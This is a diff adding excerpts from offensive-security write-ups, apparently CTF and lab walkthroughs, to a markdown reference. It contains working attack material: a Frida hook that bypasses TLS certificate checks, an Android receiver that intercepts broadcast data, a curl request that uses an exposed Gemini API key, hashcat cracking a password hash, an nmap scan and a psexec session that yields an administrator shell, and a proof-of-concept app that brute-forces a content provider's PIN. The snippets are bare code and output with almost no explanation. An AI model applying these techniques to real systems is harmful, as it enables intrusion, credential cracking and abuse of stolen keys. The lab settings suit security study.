@@ -400,3 +400,178 @@ Interceptor.replace(addr, new NativeCallback(function (trust, error) {
 var cb = new NativeCallback(function (ssl, out_alert) { return 0; }, 'int', ['pointer', 'pointer']);
 Interceptor.attach(addr, { onEnter: function (args) { args[2] = cb; } });
 ```
+
+## 23. Breaking Insecure Broadcast Receiver — A Permission Re-Delegation Bug Hiding Behind “Explicit”…
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+class NoteInterceptReceiver : BroadcastReceiver() {
+    override fun onReceive(context: Context, intent: Intent) {
+        Log.e("INTERCEPT", "note=${intent.getStringExtra("note")}")
+        Log.e("INTERCEPT", "server=${intent.getStringExtra("server")}")
+    }
+}
+```
+
+## 24. GKeyhunter Pro
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+curl -X POST "https://generativelanguage.googleapis.com/v1beta/models/gemini-2.5-flash:generateContent" \
+ -H "x-goog-api-key: TARGET_EXPOSED_KEY" \
+ -H "Content-Type: application/json" \
+ -d '{"contents":[{"parts":[{"text":"Explain how AI works in a few words"}]}]}'
+```
+
+## 25. FunboxEasyEnum | Proving Grounds | OSCP Preparation
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+┌──(root㉿user)-[/usr/share/peass/linpeas]
+└─# hashcat hash.txt /usr/share/wordlists/rockyou.txt -m 500
+hashcat (v7.1.2) starting
+OpenCL API (OpenCL 3.0 PoCL 6.0+debian  Linux, None+Asserts, RELOC, SPIR-V, LLVM 18.1.8, SLEEF, DISTRO, POCL_DEBUG) - Platform #1 [The pocl project]
+====================================================================================================================================================
+* Device #01: cpu-haswell-Intel(R) Core(TM) i5-6200U CPU @ 2.30GHz, 2894/5788 MB (1024 MB allocatable), 4MCU
+Minimum password length supported by kernel: 0
+Maximum password length supported by kernel: 256
+Minimum salt length supported by kernel: 0
+Maximum salt length supported by kernel: 256
+Comparing hashes with potfile entries. Please be patient..Hashes: 1 digests; 1 unique digests, 1 unique salts
+Bitmaps: 16 bits, 65536 entries, 0x0000ffff mask, 262144 bytes, 5/13 rotates
+Rules: 1
+Optimizers applied:
+* Zero-Byte
+* Single-Hash
+* Single-Salt
+ATTENTION! Pure (unoptimized) backend kernels selected.
+Pure kernels can crack longer passwords, but drastically reduce performance.
+If you want to switch to optimized kernels, append -O to your commandline.
+See the above message to find out about the exact limits.
+Watchdog: Temperature abort trigger set to 90c
+Initializing device kernels and memory. Please be patient.Initializing backend runtime for device #1. Please be patiHost memory allocated for this attack: 513 MB (906 MB free)
+Dictionary cache hit:
+* Filename..: /usr/share/wordlists/rockyou.txt
+* Passwords.: 14344385
+* Bytes.....: 139921507
+* Keyspace..: 14344385
+$1$|O@GOeN\$PGb9VNu29e9s6dMNJKH/R0:hiphop                 
+                                                          
+Session..........: hashcat
+Status...........: Cracked
+Hash.Mode........: 500 (md5crypt, MD5 (Unix), Cisco-IOS $1$ (MD5))
+Hash.Target......: $1$|O@GOeN\$PGb9VNu29e9s6dMNJKH/R0
+Time.Started.....: Sun May 17 05:10:01 2026 (0 secs)
+Time.Estimated...: Sun May 17 05:10:01 2026 (0 secs)
+Kernel.Feature...: Pure Kernel (password length 0-256 bytes)
+Guess.Base.......: File (/usr/share/wordlists/rockyou.txt)
+Guess.Queue......: 1/1 (100.00%)
+Speed.#01........:     5948 H/s (15.38ms) @ Accel:25 Loops:1000 Thr:1 Vec:8
+Recovered........: 1/1 (100.00%) Digests (total), 1/1 (100.00%) Digests (new)
+Progress.........: 400/14344385 (0.00%)
+Rejected.........: 0/400 (0.00%)
+Restore.Point....: 300/14344385 (0.00%)
+Restore.Sub.#01..: Salt:0 Amplifier:0-1 Iteration:0-1
+Candidate.Engine.: Device Generator
+Candidates.#01...: portugal -> dolphins
+Hardware.Mon.#01.: Temp: 64c Util: 67%
+Started: Sun May 17 05:09:56 2026
+Stopped: Sun May 17 05:10:03 2026
+```
+
+## 26. ‍♂️ Pulling Off the Heist
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+jbrown@Jabaris-MacBook-Pro heist % sudo nmap -sC -sS -sV -O -T4 10.129.5.22
+Password:
+Starting Nmap 7.98 ( https://nmap.org ) at 2026-02-24 08:16 -0500
+Nmap scan report for 10.129.5.22
+Host is up (0.085s latency).
+Not shown: 996 filtered tcp ports (no-response)
+PORT     STATE SERVICE       VERSION
+80/tcp   open  http          Microsoft IIS httpd 10.0
+|_http-server-header: Microsoft-IIS/10.0
+| http-cookie-flags: 
+|   /: 
+|     PHPSESSID: 
+|_      httponly flag not set
+| http-methods: 
+|_  Potentially risky methods: TRACE
+| http-title: Support Login Page
+|_Requested resource was login.php
+135/tcp  open  msrpc         Microsoft Windows RPC
+445/tcp  open  microsoft-ds?
+5985/tcp open  http          Microsoft HTTPAPI httpd 2.0 (SSDP/UPnP)
+|_http-server-header: Microsoft-HTTPAPI/2.0
+|_http-title: Not Found
+Warning: OSScan results may be unreliable because we could not find at least 1 open and 1 closed port
+Device type: general purpose
+Running (JUST GUESSING): Microsoft Windows 2019|10 (97%)
+OS CPE: cpe:/o:microsoft:windows_server_2019 cpe:/o:microsoft:windows_10
+Aggressive OS guesses: Windows Server 2019 (97%), Microsoft Windows 10 1903 - 21H1 (91%)
+No exact OS matches for host (test conditions non-ideal).
+Service Info: OS: Windows; CPE: cpe:/o:microsoft:windows
+Host script results:
+| smb2-security-mode: 
+|   3.1.1: 
+|_    Message signing enabled but not required
+| smb2-time: 
+|   date: 2026-02-24T13:16:46
+|_  start_date: N/A
+|_clock-skew: -43s
+OS and Service detection performed. Please report any incorrect results at https://nmap.org/submit/ .
+Nmap done: 1 IP address (1 host up) scanned in 67.16 seconds
+jbrown@Jabaris-MacBook-Pro heist %
+```
+
+## 27. ‍♂️ Pulling Off the Heist
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+jbrown@Jabaris-MacBook-Pro examples % psexec.py 'administrator@10.129.96.157'
+Impacket v0.14.0.dev0+20260219.104542.8728bbcf - Copyright Fortra, LLC and its affiliated companies 
+Password:
+[*] Requesting shares on 10.129.5.22.....
+[*] Found writable share ADMIN$
+[*] Uploading file cSugIBQB.exe
+[*] Opening SVCManager on 10.129.5.22.....
+[*] Creating service jdLr on 10.129.5.22.....
+[*] Starting service jdLr.....
+[!] Press help for extra shell commands
+Microsoft Windows [Version 10.0.17763.437]
+(c) 2018 Microsoft Corporation. All rights reserved.
+C:\Windows\system32>
+```
+
+## 28. [Walkthrough] Mobile Hacking Lab — Secure Note
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+package com.provider.poc;
+import androidx.appcompat.app.AppCompatActivity;
+import android.annotation.SuppressLint;
+import android.content.ContentResolver;
+import android.database.Cursor;
+import android.net.Uri;
+import android.os.Bundle;
+import android.util.Log;
+public class MainActivity extends AppCompatActivity {
+    @Override
+    protected void onCreate(Bundle savedInstanceState) {
+        super.onCreate(savedInstanceState);
+        setContentView(R.layout.activity_main);
+        Uri uri = Uri.parse("content://com.mobilehackinglab.securenotes.secretprovider");
+        for(int i =0; i<10000; i++){
+            String selection = "pin=" + String.format("%04d",i);
+            Cursor cursor = getContentResolver().query(uri, null, selection, null, null);
+            if(cursor != null){
+                while (cursor.moveToNext()){
+                    String result = cursor.getString(1);
+                    Log.d("Secret_Pin", i + " : " + result);
+                }
+            }
+        }
+    }
+}
+```
